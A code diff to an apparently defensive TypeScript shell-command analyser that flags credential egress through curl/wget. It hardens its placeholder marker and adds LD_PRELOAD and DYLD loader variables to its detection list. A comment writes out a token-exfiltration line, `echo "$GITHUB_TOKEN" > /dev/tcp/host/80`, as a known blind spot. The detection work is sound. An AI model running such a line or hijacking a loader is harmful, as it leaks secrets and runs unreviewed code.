@@ -24,8 +24,12 @@
  *                                                 -> `expansion`
  *   - NUL, C0 controls other than tab and newline, CR and DEL
  *                                                 -> `control-character`
- *   - source already containing the placeholder marker
- *                                                 -> `placeholder-collision`
+ *   - source already containing the placeholder marker, or the legacy
+ *     `__scph` marker text                        -> `placeholder-collision`
+ *     (defence in depth only: the marker is delimited by U+0001, a C0 control
+ *     the pre-pass refuses everywhere in the source, so no literal text, after
+ *     any quoting, escaping or joining of word segments, can ever read as a
+ *     placeholder; see `MARKER`)
  *   - compound grammar, comments, reserved words  -> `compound-grammar` (lexer)
  *   - a backslash-newline continuation outside single quotes
  *                                                 -> `continuation`
@@ -87,8 +91,10 @@
  *     guessed to be harmless); a command that assigns `CURL_HOME`,
  *     `XDG_CONFIG_HOME`, `HOME`, `WGETRC` or `SYSTEM_WGETRC` (they choose a
  *     config file that can hold `url =` / `input =`); or a command that
- *     assigns `PATH` (prefix, plain or `export`: it chooses which binary the
- *     `curl`/`wget` word runs)                     -> `sink-indirect-url`
+ *     assigns `PATH`, `LD_PRELOAD`, `LD_LIBRARY_PATH`, `DYLD_INSERT_LIBRARIES`
+ *     or `DYLD_LIBRARY_PATH` (prefix, plain or `export`: they choose which
+ *     binary or library code the `curl`/`wget` word runs)
+ *                                                 -> `sink-indirect-url`
  *   - a variable assigned in the same command (`VAR=...`, `export`,
  *     `declare`, `typeset`, `local`, `readonly`, `read`, `printf -v`) and
  *     referenced in a sink URL, or an assignment whose value references a
@@ -136,6 +142,12 @@
  *     the command never names can still hold `url =` / `input =`;
  *   - egress through DNS labels or other protocols by a binary outside the
  *     lists above (git remotes, custom tools);
+ *   - egress by a shell redirect to bash's network pseudo-files
+ *     (`echo "$GITHUB_TOKEN" > /dev/tcp/host/80`, `/dev/udp/host/53`): there
+ *     is no curl/wget statement, so such a command reads `resolved []`;
+ *   - a path-qualified command word is read by its base name: `./curl`,
+ *     `/tmp/x/curl` or `/tmp/x/wget` are modelled as curl/wget even though
+ *     they may be any binary;
  *   - a word that names a credential in a URL operand or URL-option value
  *     slot is recorded as an effect even when it is unquoted and could
  *     field-split; the record over-claims rather than reports `resolved []`;
@@ -199,9 +211,23 @@ export interface ShadowEffectsObservation {
   effects: ShadowEffect[];
 }
 
-/** Placeholder pieces are `__scph<n>__`; the marker must not occur in the source. */
-const MARKER = '__scph';
-const PLACEHOLDER_RE = /__scph(\d+)__/g;
+/**
+ * Placeholder pieces are `\u0001scph<n>\u0001`. U+0001 is a C0 control the
+ * pre-pass refuses anywhere in the source (bare, quoted or escaped), and the
+ * 1A lexer copies it through unchanged inside bare and double-quoted
+ * segments, so every U+0001 in a lexed word came from the pre-pass. No
+ * literal text, however its segments are quoted, escaped or joined
+ * (`'__sc''ph9'"$T"`, `\_\_scph0__`), can therefore form or complete a
+ * placeholder, and a match on joined word text is always a genuine one.
+ * (A `__scph<n>__` marker made of printable text could be assembled across
+ * adjacent literal segments and consume the start of a genuine placeholder.)
+ */
+const MARKER_DELIM = '\u0001';
+const MARKER = `${MARKER_DELIM}scph`;
+const PLACEHOLDER_RE = /\u0001scph(\d+)\u0001/g;
+/** The pre-round-5 printable marker text: still refused in source, as defence in depth. */
+const LEGACY_MARKER_TEXT = '__scph';
+const placeholder = (index: number): string => `${MARKER}${index}${MARKER_DELIM}`;
 
 interface Prepassed { text: string; names: string[] }
 
@@ -221,7 +247,7 @@ function isRefusedControl(code: number): boolean {
  * One forward pass: each code unit is read once.
  */
 export function placeholderPrepass(source: string): Prepassed | { reason: ShadowUnresolvedReason } {
-  if (source.includes(MARKER)) return { reason: 'placeholder-collision' };
+  if (source.includes(MARKER) || source.includes(LEGACY_MARKER_TEXT)) return { reason: 'placeholder-collision' };
   const out: string[] = [];
   const names: string[] = [];
   let quote: 'none' | 'single' | 'double' = 'none';
@@ -264,7 +290,7 @@ export function placeholderPrepass(source: string): Prepassed | { reason: Shadow
       if (!isNameStart(source[j])) return { reason: 'expansion' };
       while (isNameChar(source[j])) j++;
       if (source[j] !== '}') return { reason: 'expansion' };
-      out.push(`${MARKER}${names.length}__`);
+      out.push(placeholder(names.length));
       names.push(source.slice(i + 2, j));
       i = j + 1;
       continue;
@@ -272,7 +298,7 @@ export function placeholderPrepass(source: string): Prepassed | { reason: Shadow
     if (isNameStart(next)) {
       let j = i + 1;
       while (isNameChar(source[j])) j++;
-      out.push(`${MARKER}${names.length}__`);
+      out.push(placeholder(names.length));
       names.push(source.slice(i + 1, j));
       i = j;
       continue;
@@ -800,12 +826,17 @@ const SHELL_SET_NAMES: ReadonlySet<string> = new Set([
 
 /**
  * Environment variables that choose a curl/wget config file (which can hold
- * `url =` / `input =`), or, for `PATH`, which binary a `curl`/`wget` word
- * runs (`PATH=./x curl ...`). Assigned in the command (prefix, plain or
+ * `url =` / `input =`), or, for `PATH` and the loader variables, which binary
+ * or library code a `curl`/`wget` word runs (`PATH=./x curl ...`,
+ * `LD_PRELOAD=./x.so curl ...`). A path-qualified `./curl` is still read as
+ * curl (see KNOWN LIMITS). Assigned in the command (prefix, plain or
  * `export`) with any sink present: `sink-indirect-url`.
  */
 const CONFIG_ENV_NAMES: ReadonlySet<string> = new Set([
   'CURL_HOME', 'XDG_CONFIG_HOME', 'HOME', 'WGETRC', 'SYSTEM_WGETRC', 'PATH',
+  // Dynamic-loader variables replace code inside whatever the `curl`/`wget`
+  // word runs, exactly as `PATH=./x curl` replaces the binary.
+  'LD_PRELOAD', 'LD_LIBRARY_PATH', 'DYLD_INSERT_LIBRARIES', 'DYLD_LIBRARY_PATH',
 ]);
 
 const isStatementBreak = (t: Token): boolean =>
@@ -839,8 +870,9 @@ export function shadowEffectsForCommand(command: string): ShadowEffectsObservati
   /** Records the statement's effects; returns a reason when it cannot be described. */
   const flush = (words: WordToken[]): ShadowUnresolvedReason | null => {
     for (const w of words) {
-      // `$X=y` is a command word in the shell, not an assignment; the lexer
-      // cannot tell, so the statement is not described.
+      // `$X=y` is a command word in the shell, not an assignment. The U+0001
+      // marker is not a name character, so the lexer already reads it as the
+      // command word (`dynamic-command`); this check stays as defence in depth.
       if (w.role === 'assignment' && (w.assignmentName ?? '').includes(MARKER)) return 'expansion';
     }
     const cmd = words.find(w => w.role === 'command');
